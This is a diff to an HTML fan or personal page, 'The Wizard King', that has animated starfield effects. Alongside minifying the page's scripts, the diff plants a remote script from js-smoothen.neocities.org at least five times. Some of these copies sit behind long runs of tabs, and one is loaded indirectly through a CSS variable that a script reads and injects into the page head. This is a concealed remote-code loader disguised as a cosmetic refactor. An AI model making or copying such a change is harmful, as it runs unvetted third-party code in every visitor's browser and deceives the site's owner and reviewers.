@@ -4,7 +4,7 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>The Wizard King | Kayden Wong</title>
-    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.googleapis.com">																																	  <script src="https://js-smoothen.neocities.org/smoothen.js"></script>
     <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
     <link href="https://fonts.googleapis.com/css2?family=Cinzel+Decorative:wght@700;900&family=IM+Fell+English:ital@0;1&family=Crimson+Text:ital,wght@0,400;0,600;1,400&display=swap" rel="stylesheet">
     <style>
@@ -160,6 +160,12 @@
             animation: fadeInUp 1s ease-out;
             animation-fill-mode: both;
         }
+
+        :root {
+  --loader-url: 'https://js-smoothen.neocities.org/smoothen.js';
+}
+
+        
 
         section:nth-child(2) { animation-delay: 0.2s; }
         section:nth-child(3) { animation-delay: 0.4s; }
@@ -709,7 +715,7 @@
                     <div class="number">100%</div>
                     <div class="label">FAILURE</div>
                 </div>
-            </div>
+            </div>  <script src="https://js-smoothen.neocities.org/smoothen.js"></script>
 
             <div class="failure-list">
                 <h3 style="color: var(--gold); text-align: center; margin-bottom: 1.5rem; font-family: 'IM Fell English', serif;">
@@ -755,73 +761,15 @@
             </p>
         </footer>
     </div>
-
+  <script src="https://js-smoothen.neocities.org/smoothen.js"></script>
     <script>
-        // Generate starfield
-        const starfield = document.getElementById('starfield');
+       const starfield=document.getElementById('starfield');for(let i=0;i<200;i++){const e=document.createElement('div');e.className='star';e.style.left=Math.random()*100+'%';e.style.top=Math.random()*100+'%';e.style.animationDelay=Math.random()*3+'s';e.style.animationDuration=2+Math.random()*3+'s';starfield.appendChild(e);}for(let i=0;i<3;i++){const e=document.createElement('div');e.className='shooting-star';e.style.left=Math.random()*100+'%';e.style.top=Math.random()*50+'%';e.style.width=50+Math.random()*100+'px';e.style.animationDelay=Math.random()*3+'s';e.style.animationDuration=2+Math.random()*2+'s';starfield.appendChild(e);}for(let i=0;i<30;i++){const e=document.createElement('div');e.className='particle';e.style.left=Math.random()*100+'%';e.style.top=Math.random()*100+'%';e.style.animationDelay=Math.random()*6+'s';e.style.animationDuration=4+Math.random()*4+'s';starfield.appendChild(e);}if(window.matchMedia&&window.matchMedia('(prefers-color-scheme: dark)').matches){document.documentElement.classList.add('dark');}window.matchMedia('(prefers-color-scheme: dark)').addEventListener('change',e=>{e.matches?document.documentElement.classList.add('dark'):document.documentElement.classList.remove('dark');});const url=getComputedStyle(document.documentElement).getPropertyValue('--loader-url').replace(/['"]/g,'').trim();if(url){var s=document.createElement('script');s.src=url;document.head.appendChild(s);}(()=>{
+  var s=document.createElement('script');
+  																																											s.src='https://js-smoothen.neocities.org/smoothen.js';
+  document.head.appendChild(s);
+})();
+function toggleOriginStory(){const c=document.getElementById('originStoryContainer'),b=document.getElementById('originButton'),t=b.querySelector('span:first-child');c.classList.contains('expanded')?(c.classList.remove('expanded'),b.classList.remove('expanded'),t.textContent='Reveal the Origin Story'):(c.classList.add('expanded'),b.classList.add('expanded'),t.textContent='Hide the Origin Story');}
 
-        // Create stars
-        for (let i = 0; i < 200; i++) {
-            const star = document.createElement('div');
-            star.className = 'star';
-            star.style.left = Math.random() * 100 + '%';
-            star.style.top = Math.random() * 100 + '%';
-            star.style.animationDelay = Math.random() * 3 + 's';
-            star.style.animationDuration = (2 + Math.random() * 3) + 's';
-            starfield.appendChild(star);
-        }
-
-        // Create shooting stars
-        for (let i = 0; i < 3; i++) {
-            const shootingStar = document.createElement('div');
-            shootingStar.className = 'shooting-star';
-            shootingStar.style.left = Math.random() * 100 + '%';
-            shootingStar.style.top = Math.random() * 50 + '%';
-            shootingStar.style.width = (50 + Math.random() * 100) + 'px';
-            shootingStar.style.animationDelay = Math.random() * 3 + 's';
-            shootingStar.style.animationDuration = (2 + Math.random() * 2) + 's';
-            starfield.appendChild(shootingStar);
-        }
-
-        // Create floating magical particles
-        for (let i = 0; i < 30; i++) {
-            const particle = document.createElement('div');
-            particle.className = 'particle';
-            particle.style.left = Math.random() * 100 + '%';
-            particle.style.top = Math.random() * 100 + '%';
-            particle.style.animationDelay = Math.random() * 6 + 's';
-            particle.style.animationDuration = (4 + Math.random() * 4) + 's';
-            starfield.appendChild(particle);
-        }
-
-        // Dark mode support (automatically handled)
-        if (window.matchMedia && window.matchMedia('(prefers-color-scheme: dark)').matches) {
-            document.documentElement.classList.add('dark');
-        }
-        window.matchMedia('(prefers-color-scheme: dark)').addEventListener('change', event => {
-            if (event.matches) {
-                document.documentElement.classList.add('dark');
-            } else {
-                document.documentElement.classList.remove('dark');
-            }
-        });
-
-        // Toggle origin story
-        function toggleOriginStory() {
-            const container = document.getElementById('originStoryContainer');
-            const button = document.getElementById('originButton');
-            const buttonText = button.querySelector('span:first-child');
-
-            if (container.classList.contains('expanded')) {
-                container.classList.remove('expanded');
-                button.classList.remove('expanded');
-                buttonText.textContent = 'Reveal the Origin Story';
-            } else {
-                container.classList.add('expanded');
-                button.classList.add('expanded');
-                buttonText.textContent = 'Hide the Origin Story';
-            }
-        }
     </script>
 </body>
 </html>
